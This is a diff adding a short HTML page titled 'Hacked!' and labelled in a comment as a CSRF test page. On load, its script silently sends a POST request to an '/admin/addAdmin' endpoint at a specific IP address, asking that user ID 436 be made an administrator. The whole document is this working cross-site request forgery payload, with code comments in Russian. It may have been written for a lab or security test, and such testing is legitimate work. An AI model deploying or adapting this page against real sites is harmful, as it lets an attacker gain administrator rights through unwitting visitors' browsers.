@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Hacked!</title>
+</head>
+<body>
+    <!--Test csrf page-->
+    <h1>H3110 fr13nd!!!</h1>
+    <form id="f" action="http://83.222.17.86:3000/admin/addAdmin" method="post"></form>
+
+    <script>
+        // Данные для отправки
+        const payload = { userId: 436 };
+
+        // Создаём запрос и отправляем JSON
+        window.addEventListener('DOMContentLoaded', () => {
+        const form = document.getElementById('f');
+
+        // Используем fetch для отправки JSON через POST
+        fetch(form.action, {
+            method: form.method.toUpperCase(),
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload),
+        }).catch(err => {
+            console.error('Send error:', err);
+        });
+        });
+    </script>
+
+</body>
+</html>
